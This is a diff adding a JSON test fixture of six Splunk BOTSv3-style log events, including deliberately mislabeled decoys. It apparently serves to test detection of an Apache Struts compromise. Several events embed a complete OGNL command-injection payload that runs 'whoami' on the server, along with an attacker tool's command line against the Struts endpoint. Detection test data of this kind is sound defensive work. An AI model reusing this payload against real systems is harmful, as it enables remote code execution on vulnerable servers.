@@ -1,0 +1,194 @@
+[
+  {
+    "event_id": "shoulder-sysmon-before",
+    "timestamp": "2018-08-20T10:30:00.000Z",
+    "index": "botsv3",
+    "source": "WinEventLog:Microsoft-Windows-Sysmon/Operational",
+    "sourcetype": "XmlWinEventLog:Microsoft-Windows-Sysmon/Operational",
+    "host": "FYODOR-L",
+    "source_ip": null,
+    "destination_ip": null,
+    "source_port": null,
+    "destination_port": null,
+    "username": "AzureAD\\FyodorMalteskesko",
+    "http_method": null,
+    "url": null,
+    "uri_path": null,
+    "status_code": null,
+    "command": "C:\\Windows\\System32\\svchost.exe -k netsvcs",
+    "process": "C:\\Windows\\System32\\svchost.exe",
+    "parent_process": "C:\\Windows\\System32\\services.exe",
+    "signature": "benign_shoulder",
+    "attack_category": null,
+    "mitre_techniques": [
+      "T1190",
+      "T1059.004"
+    ],
+    "tactics": [
+      "initial-access",
+      "execution"
+    ],
+    "severity": "informational",
+    "event_message": "<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385F-C22A-43E0-BF4C-06F5698FFBD9}'/><EventID>1</EventID><Version>5</Version><Level>4</Level><Task>1</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2018-08-20T11:05:40.370483900Z'/><EventRecordID>34343</EventRecordID><Correlation/><Execution ProcessID='10440' ThreadID='2904'/><Channel>Microsoft-Windows-Sysmon/Operational</Channel><Computer>FYODOR-L.froth.ly</Computer><Security UserID='S-1-5-18'/></System><EventData><Data Name='UtcTime'>2018-08-20 11:05:40.367</Data><Data Name='ProcessGuid'>{EBF7A186-D275-5B58-0000-0010F3A02202}</Data><Data Name='ProcessId'>7052</Data><Data Name='Image'>C:\\Windows\\Temp\\unziped\\lsof-master\\iexeplorer.exe</Data><Data Name='FileVersion'>?</Data><Data Name='Description'>?</Data><Data Name='Product'>?</Data><Data Name='Company'>?</Data><Data Name='CommandLine'>\"C:\\windows\\temp\\unziped\\lsof-master\\iexeplorer.exe\" http://192.168.9.30:8080/frothlyinventory/showcase.action whoami</Data><Data Name='CurrentDirectory'>C:\\windows\\temp\\unziped\\lsof-master\\</Data><Data Name='User'>AzureAD\\FyodorMalteskesko</Data><Data Name='LogonGuid'>{EBF7A186-8503-5B57-0000-0020981C0901}</Data><Data Name='LogonId'>0x1091c98</Data><Data Name='TerminalSessionId'>3</Data><Data Name='IntegrityLevel'>High</Data><Data Name='Hashes'>MD5=655D76930C77B713864CD26E386F1DE7,SHA256=EC732909362C261F3D7DF4A1D68BAA0133509\u2026[truncated]"
+  },
+  {
+    "event_id": "shoulder-http-before",
+    "timestamp": "2018-08-20T10:30:00.000Z",
+    "index": "botsv3",
+    "source": "stream:http",
+    "sourcetype": "stream:http",
+    "host": "hoth",
+    "source_ip": "192.168.8.103",
+    "destination_ip": "192.168.9.30",
+    "source_port": 65238,
+    "destination_port": 8080,
+    "username": null,
+    "http_method": "POST",
+    "url": "192.168.9.30:8080/frothlyinventory/index.action",
+    "uri_path": "/frothlyinventory/index.action",
+    "status_code": 200,
+    "command": null,
+    "process": null,
+    "parent_process": null,
+    "signature": "benign_shoulder",
+    "attack_category": null,
+    "mitre_techniques": [
+      "T1190",
+      "T1059.004"
+    ],
+    "tactics": [
+      "initial-access",
+      "execution"
+    ],
+    "severity": "informational",
+    "event_message": "{\"endtime\":\"2018-08-20T11:05:43.345857Z\",\"timestamp\":\"2018-08-20T11:05:40.694678Z\",\"bytes\":1579,\"src_mac\":\"00:21:A0:AA:0B:BC\",\"src_port\":65238,\"bytes_in\":1469,\"dest_ip\":\"192.168.9.30\",\"dest_mac\":\"00:0C:29:FB:12:05\",\"dest_port\":8080,\"bytes_out\":110,\"time_taken\":2731518,\"transport\":\"tcp\",\"flow_id\":\"39b35f33-6559-4637-b706-3e2bf68b9fa7\",\"src_ip\":\"192.168.8.103\",\"http_comment\":\"HTTP/1.1 200 OK\",\"http_content_length\":8,\"form_data\":\"age=1&__checkbox_bustedBefore=true&name=${(#szgx='multipart/form-data').(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).(#_memberAccess?(#_memberAccess=#dm):((#container=#context['com.opensymphony.xwork2.ActionContext.container']).(#ognlUtil=#container.getInstance(@com.opensymphony.xwork2.ognl.OgnlUtil@class)).(#ognlUtil.getExcludedPackageNames().clear()).(#ognlUtil.getExcludedClasses().clear()).(#context.setMemberAccess(#dm)))).(#cmd='whoami').(#iswin=(@java.lang.System@getProperty('os.name').toLowerCase().contains('win'))).(#cmds=(#iswin?{'cmd.exe','/c',#cmd}:{'/bin/bash','-c',#cmd})).(#p=new java.lang.ProcessBuilder(#cmds)).(#p.redirectErrorStream(true)).(#process=#p.start()).(#ros=(@org.apache.struts2.ServletActionContext@getResponse().getOutputStream())).(@org.apache.commons.io.IOUtils@copy(#process.getInputStream(),#ros)).(#ros.close())}&description=1\",\"site\":\"192.168.9.30:8080\",\"http_method\":\"POST\",\"server\":\"Apache-Coyote/1.1\",\"status\":200,\"uri_path\":\"/frothlyinventory/integration/saveGangster.action\",\"http_user_agent\":\"python-requests/2.18.4\",\"pro\u2026[truncated]"
+  },
+  {
+    "event_id": "shoulder-sysmon-after",
+    "timestamp": "2018-08-20T11:40:00.000Z",
+    "index": "botsv3",
+    "source": "WinEventLog:Microsoft-Windows-Sysmon/Operational",
+    "sourcetype": "XmlWinEventLog:Microsoft-Windows-Sysmon/Operational",
+    "host": "FYODOR-L",
+    "source_ip": null,
+    "destination_ip": null,
+    "source_port": null,
+    "destination_port": null,
+    "username": "AzureAD\\FyodorMalteskesko",
+    "http_method": null,
+    "url": null,
+    "uri_path": null,
+    "status_code": null,
+    "command": "C:\\Windows\\System32\\svchost.exe -k netsvcs",
+    "process": "C:\\Windows\\System32\\svchost.exe",
+    "parent_process": "C:\\Windows\\System32\\services.exe",
+    "signature": "benign_shoulder",
+    "attack_category": null,
+    "mitre_techniques": [
+      "T1190",
+      "T1059.004"
+    ],
+    "tactics": [
+      "initial-access",
+      "execution"
+    ],
+    "severity": "informational",
+    "event_message": "<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385F-C22A-43E0-BF4C-06F5698FFBD9}'/><EventID>1</EventID><Version>5</Version><Level>4</Level><Task>1</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2018-08-20T11:05:40.370483900Z'/><EventRecordID>34343</EventRecordID><Correlation/><Execution ProcessID='10440' ThreadID='2904'/><Channel>Microsoft-Windows-Sysmon/Operational</Channel><Computer>FYODOR-L.froth.ly</Computer><Security UserID='S-1-5-18'/></System><EventData><Data Name='UtcTime'>2018-08-20 11:05:40.367</Data><Data Name='ProcessGuid'>{EBF7A186-D275-5B58-0000-0010F3A02202}</Data><Data Name='ProcessId'>7052</Data><Data Name='Image'>C:\\Windows\\Temp\\unziped\\lsof-master\\iexeplorer.exe</Data><Data Name='FileVersion'>?</Data><Data Name='Description'>?</Data><Data Name='Product'>?</Data><Data Name='Company'>?</Data><Data Name='CommandLine'>\"C:\\windows\\temp\\unziped\\lsof-master\\iexeplorer.exe\" http://192.168.9.30:8080/frothlyinventory/showcase.action whoami</Data><Data Name='CurrentDirectory'>C:\\windows\\temp\\unziped\\lsof-master\\</Data><Data Name='User'>AzureAD\\FyodorMalteskesko</Data><Data Name='LogonGuid'>{EBF7A186-8503-5B57-0000-0020981C0901}</Data><Data Name='LogonId'>0x1091c98</Data><Data Name='TerminalSessionId'>3</Data><Data Name='IntegrityLevel'>High</Data><Data Name='Hashes'>MD5=655D76930C77B713864CD26E386F1DE7,SHA256=EC732909362C261F3D7DF4A1D68BAA0133509\u2026[truncated]"
+  },
+  {
+    "event_id": "shoulder-http-after",
+    "timestamp": "2018-08-20T11:40:00.000Z",
+    "index": "botsv3",
+    "source": "stream:http",
+    "sourcetype": "stream:http",
+    "host": "hoth",
+    "source_ip": "192.168.8.103",
+    "destination_ip": "192.168.9.30",
+    "source_port": 65238,
+    "destination_port": 8080,
+    "username": null,
+    "http_method": "POST",
+    "url": "192.168.9.30:8080/frothlyinventory/index.action",
+    "uri_path": "/frothlyinventory/index.action",
+    "status_code": 200,
+    "command": null,
+    "process": null,
+    "parent_process": null,
+    "signature": "benign_shoulder",
+    "attack_category": null,
+    "mitre_techniques": [
+      "T1190",
+      "T1059.004"
+    ],
+    "tactics": [
+      "initial-access",
+      "execution"
+    ],
+    "severity": "informational",
+    "event_message": "{\"endtime\":\"2018-08-20T11:05:43.345857Z\",\"timestamp\":\"2018-08-20T11:05:40.694678Z\",\"bytes\":1579,\"src_mac\":\"00:21:A0:AA:0B:BC\",\"src_port\":65238,\"bytes_in\":1469,\"dest_ip\":\"192.168.9.30\",\"dest_mac\":\"00:0C:29:FB:12:05\",\"dest_port\":8080,\"bytes_out\":110,\"time_taken\":2731518,\"transport\":\"tcp\",\"flow_id\":\"39b35f33-6559-4637-b706-3e2bf68b9fa7\",\"src_ip\":\"192.168.8.103\",\"http_comment\":\"HTTP/1.1 200 OK\",\"http_content_length\":8,\"form_data\":\"age=1&__checkbox_bustedBefore=true&name=${(#szgx='multipart/form-data').(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).(#_memberAccess?(#_memberAccess=#dm):((#container=#context['com.opensymphony.xwork2.ActionContext.container']).(#ognlUtil=#container.getInstance(@com.opensymphony.xwork2.ognl.OgnlUtil@class)).(#ognlUtil.getExcludedPackageNames().clear()).(#ognlUtil.getExcludedClasses().clear()).(#context.setMemberAccess(#dm)))).(#cmd='whoami').(#iswin=(@java.lang.System@getProperty('os.name').toLowerCase().contains('win'))).(#cmds=(#iswin?{'cmd.exe','/c',#cmd}:{'/bin/bash','-c',#cmd})).(#p=new java.lang.ProcessBuilder(#cmds)).(#p.redirectErrorStream(true)).(#process=#p.start()).(#ros=(@org.apache.struts2.ServletActionContext@getResponse().getOutputStream())).(@org.apache.commons.io.IOUtils@copy(#process.getInputStream(),#ros)).(#ros.close())}&description=1\",\"site\":\"192.168.9.30:8080\",\"http_method\":\"POST\",\"server\":\"Apache-Coyote/1.1\",\"status\":200,\"uri_path\":\"/frothlyinventory/integration/saveGangster.action\",\"http_user_agent\":\"python-requests/2.18.4\",\"pro\u2026[truncated]"
+  },
+  {
+    "event_id": "c67a6f674f8104bd840cd57d4cf5a093f7f39d7662295d628b8bcc2b21010204",
+    "timestamp": "2018-08-20T11:05:43.345Z",
+    "index": "botsv3",
+    "source": "stream:http",
+    "sourcetype": "stream:http",
+    "host": "hoth",
+    "source_ip": "192.168.8.103",
+    "destination_ip": "192.168.9.30",
+    "source_port": 65238,
+    "destination_port": 8080,
+    "username": null,
+    "http_method": "POST",
+    "url": "192.168.9.30:8080/frothlyinventory/integration/saveGangster.action",
+    "uri_path": "/frothlyinventory/integration/saveGangster.action",
+    "status_code": 200,
+    "command": "whoami",
+    "process": null,
+    "parent_process": null,
+    "signature": "Apache Struts OGNL command injection",
+    "attack_category": "command_injection",
+    "mitre_techniques": [
+      "T1190",
+      "T1059.004"
+    ],
+    "tactics": [
+      "initial-access",
+      "execution"
+    ],
+    "severity": "critical",
+    "event_message": "{\"endtime\":\"2018-08-20T11:05:43.345857Z\",\"timestamp\":\"2018-08-20T11:05:40.694678Z\",\"bytes\":1579,\"src_mac\":\"00:21:A0:AA:0B:BC\",\"src_port\":65238,\"bytes_in\":1469,\"dest_ip\":\"192.168.9.30\",\"dest_mac\":\"00:0C:29:FB:12:05\",\"dest_port\":8080,\"bytes_out\":110,\"time_taken\":2731518,\"transport\":\"tcp\",\"flow_id\":\"39b35f33-6559-4637-b706-3e2bf68b9fa7\",\"src_ip\":\"192.168.8.103\",\"http_comment\":\"HTTP/1.1 200 OK\",\"http_content_length\":8,\"form_data\":\"age=1&__checkbox_bustedBefore=true&name=${(#szgx='multipart/form-data').(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).(#_memberAccess?(#_memberAccess=#dm):((#container=#context['com.opensymphony.xwork2.ActionContext.container']).(#ognlUtil=#container.getInstance(@com.opensymphony.xwork2.ognl.OgnlUtil@class)).(#ognlUtil.getExcludedPackageNames().clear()).(#ognlUtil.getExcludedClasses().clear()).(#context.setMemberAccess(#dm)))).(#cmd='whoami').(#iswin=(@java.lang.System@getProperty('os.name').toLowerCase().contains('win'))).(#cmds=(#iswin?{'cmd.exe','/c',#cmd}:{'/bin/bash','-c',#cmd})).(#p=new java.lang.ProcessBuilder(#cmds)).(#p.redirectErrorStream(true)).(#process=#p.start()).(#ros=(@org.apache.struts2.ServletActionContext@getResponse().getOutputStream())).(@org.apache.commons.io.IOUtils@copy(#process.getInputStream(),#ros)).(#ros.close())}&description=1\",\"site\":\"192.168.9.30:8080\",\"http_method\":\"POST\",\"server\":\"Apache-Coyote/1.1\",\"status\":200,\"uri_path\":\"/frothlyinventory/integration/saveGangster.action\",\"http_user_agent\":\"python-requests/2.18.4\",\"pro\u2026[truncated]"
+  },
+  {
+    "event_id": "crosshost-process",
+    "timestamp": "2018-08-20T11:05:45.000Z",
+    "index": "botsv3",
+    "source": "WinEventLog:Microsoft-Windows-Sysmon/Operational",
+    "sourcetype": "XmlWinEventLog:Microsoft-Windows-Sysmon/Operational",
+    "host": "WRON-HOST",
+    "source_ip": null,
+    "destination_ip": null,
+    "source_port": null,
+    "destination_port": null,
+    "username": "AzureAD\\FyodorMalteskesko",
+    "http_method": null,
+    "url": null,
+    "uri_path": null,
+    "status_code": null,
+    "command": "\"C:\\windows\\temp\\unziped\\lsof-master\\iexeplorer.exe\" http://192.168.9.30:8080/frothlyinventory/showcase.action whoami",
+    "process": "C:\\Windows\\Temp\\unziped\\lsof-master\\iexeplorer.exe",
+    "parent_process": "C:\\Windows\\Temp\\unziped\\lsof-master\\iexeplorer.exe",
+    "signature": "Attacker tool executing commands through vulnerable Struts endpoint",
+    "attack_category": "command_injection",
+    "mitre_techniques": [
+      "T1190",
+      "T1059.004"
+    ],
+    "tactics": [
+      "initial-access",
+      "execution"
+    ],
+    "severity": "critical",
+    "event_message": "<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385F-C22A-43E0-BF4C-06F5698FFBD9}'/><EventID>1</EventID><Version>5</Version><Level>4</Level><Task>1</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2018-08-20T11:05:40.370483900Z'/><EventRecordID>34343</EventRecordID><Correlation/><Execution ProcessID='10440' ThreadID='2904'/><Channel>Microsoft-Windows-Sysmon/Operational</Channel><Computer>FYODOR-L.froth.ly</Computer><Security UserID='S-1-5-18'/></System><EventData><Data Name='UtcTime'>2018-08-20 11:05:40.367</Data><Data Name='ProcessGuid'>{EBF7A186-D275-5B58-0000-0010F3A02202}</Data><Data Name='ProcessId'>7052</Data><Data Name='Image'>C:\\Windows\\Temp\\unziped\\lsof-master\\iexeplorer.exe</Data><Data Name='FileVersion'>?</Data><Data Name='Description'>?</Data><Data Name='Product'>?</Data><Data Name='Company'>?</Data><Data Name='CommandLine'>\"C:\\windows\\temp\\unziped\\lsof-master\\iexeplorer.exe\" http://192.168.9.30:8080/frothlyinventory/showcase.action whoami</Data><Data Name='CurrentDirectory'>C:\\windows\\temp\\unziped\\lsof-master\\</Data><Data Name='User'>AzureAD\\FyodorMalteskesko</Data><Data Name='LogonGuid'>{EBF7A186-8503-5B57-0000-0020981C0901}</Data><Data Name='LogonId'>0x1091c98</Data><Data Name='TerminalSessionId'>3</Data><Data Name='IntegrityLevel'>High</Data><Data Name='Hashes'>MD5=655D76930C77B713864CD26E386F1DE7,SHA256=EC732909362C261F3D7DF4A1D68BAA0133509\u2026[truncated]"
+  }
+]
